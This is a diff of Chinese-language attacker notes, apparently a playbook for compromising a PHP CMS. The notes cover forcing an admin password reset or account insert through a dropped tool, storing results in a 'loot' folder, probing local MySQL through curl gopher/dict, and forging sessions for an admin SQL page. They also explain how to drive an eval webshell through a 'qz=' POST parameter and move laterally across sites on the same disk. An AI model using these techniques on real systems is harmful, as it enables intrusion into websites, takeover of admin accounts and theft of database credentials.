@@ -24,7 +24,7 @@ upload / xzfile(远程下载: `xzurl`+`filename`+`templeturld` 全可控) / rena
 1. `JZPLUGINS` 未定义 → 文件头补 `define('JZPLUGINS', JZROOT.'/plugins')`
 2. `GetIP()` 未定义 → glob require 全部 `source/function/function_*.php`
 3. 自建版重写时注意: PHP 双引号字符串内插会吃掉变量 → 用单引号
-- 交互: GET 列出现有管理员;POST `userid=&pwd=<REDACTED> → `UPDATE zz_admin SET pwd=substr(md5(pwd),5,20)`(用户不存在则 INSERT)。
+- 交互: GET 列出现有管理员;POST `userid=&pwd=&dopost=reset` → `UPDATE zz_admin SET pwd=substr(md5(pwd),5,20)`(用户不存在则 INSERT)。
 - 修复版本战役存于 `loot/tools_WORKING.php`。
 
 ## 3. 登录后台
@@ -61,7 +61,7 @@ upload / xzfile(远程下载: `xzurl`+`filename`+`templeturld` 全可控) / rena
 - `open_basedir` 常见 `/www/wwwroot/<site>/:/tmp/` — 别 scandir 整个 `/www/wwwroot`。
 - curl 常含 gopher/dict: 本机 3306 能吐 banner; 对外 MySQL 仍白名单。
 - `sys_sql_query.php?dopost=query` 需 **真后台 session**; 仅 PHPSESSID 伪造+soft cookie 对 HTTP 入口常 302, 别空转。
-- 落盘纪律: 读到 `dbpwd` 立刻 redact, loot 只留 `db=… user=… host=… pwd=<REDACTED>
+- 落盘纪律: 读到 `dbpwd` 立刻 redact, loot 只留 `db=… user=… host=… pwd=[REDACTED]`。
 
 ## 6. qz/eval 马用法 + 同盘批量横向(2026-09-22)
 - **POST `qz=` 内容 = 纯 PHP 语句**(如 `echo md5(1); $m=new mysqli(...);`), **不要**包 `<?php ?>` → 否则 `eval()'d code` Parse error unexpected `<`。
